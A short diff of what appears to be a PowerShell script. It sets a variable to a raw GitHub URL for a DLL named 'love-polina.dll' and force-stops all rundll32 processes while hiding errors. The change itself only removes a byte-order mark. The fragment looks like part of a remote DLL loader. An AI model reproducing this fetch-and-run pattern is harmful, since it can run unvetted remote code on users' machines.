@@ -1,4 +1,4 @@
-﻿$DLL_URL = "https://raw.githubusercontent.com/broodeikoo-dev/polina/main/love-polina.dll"
+$DLL_URL = "https://raw.githubusercontent.com/broodeikoo-dev/polina/main/love-polina.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
